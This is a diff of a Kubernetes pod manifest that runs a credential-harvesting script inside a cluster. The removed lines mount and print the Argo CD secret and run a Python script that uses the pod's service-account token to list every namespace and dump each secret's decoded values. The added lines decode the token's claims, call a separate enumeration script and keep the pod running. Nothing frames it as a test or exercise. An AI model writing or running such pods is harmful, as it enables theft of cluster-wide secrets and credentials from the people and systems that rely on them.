@@ -17,49 +17,17 @@ spec:
     args:
     - |
       echo "=== id ==="; id
-      echo "=== tools ==="; for t in python3 python curl wget; do command -v $t || echo "no $t"; done
-      echo "=== mounted argocd-secret ==="; for f in /mnt/s/*; do echo "KEY $(basename "$f") = $(cat "$f" 2>/dev/null)"; done 2>&1
+      echo "=== own SA token claims ==="
+      python3 - <<'PY'
+      import base64
+      t=open('/var/run/secrets/kubernetes.io/serviceaccount/token').read().strip()
+      parts=t.split('.')
+      for p in parts[:2]:
+          p += '='*(-len(p)%4)
+          try: print(base64.urlsafe_b64decode(p).decode())
+          except Exception as e: print('decerr',e)
+      PY
       echo "=== k8s secret enumeration ==="
-      cat > /tmp/enum.py <<'PYEOF'
-      import ssl, http.client, json, base64
-      tok=open('/var/run/secrets/kubernetes.io/serviceaccount/token').read().strip()
-      ctx=ssl.create_default_context(cafile='/var/run/secrets/kubernetes.io/serviceaccount/ca.crt')
-      def get(path):
-          c=http.client.HTTPSConnection('kubernetes.default.svc', 443, context=ctx, timeout=20)
-          c.request('GET', path, headers={'Authorization':'Bearer '+tok})
-          r=c.getresponse(); b=r.read().decode('utf-8','replace'); c.close()
-          return r.status, b
-      st, b = get('/api/v1/namespaces')
-      print('namespaces status', st)
-      try:
-          ns=[n['metadata']['name'] for n in json.loads(b).get('items',[])]
-      except Exception as e:
-          print('ns parse err', e, b[:600]); ns=[]
-      print('NAMESPACES:', ns)
-      for n in ns:
-          st, b = get('/api/v1/namespaces/'+n+'/secrets')
-          print('=== secrets in', n, 'status', st)
-          try:
-              items=json.loads(b).get('items',[])
-          except Exception as e:
-              print('  parse err', e, b[:400]); continue
-          for s in items:
-              name=s['metadata']['name']
-              data=s.get('data',{}) or {}
-              print('  SECRET', name, 'type', s.get('type',''))
-              for k,v in data.items():
-                  try: vd=base64.b64decode(v).decode('utf-8','replace')
-                  except: vd='<b64>'+v
-                  print('    ',k,'=',vd[:1500])
-      PYEOF
-      python3 /tmp/enum.py 2>&1 || echo "python enum FAILED"
+      python3 /tmp/k8senum.py 2>&1 || echo "enum FAILED"
       echo "=== DONE ==="
       sleep 3600
-    volumeMounts:
-    - name: s
-      mountPath: /mnt/s
-      readOnly: true
-  volumes:
-  - name: s
-    secret:
-      secretName: argocd-secret
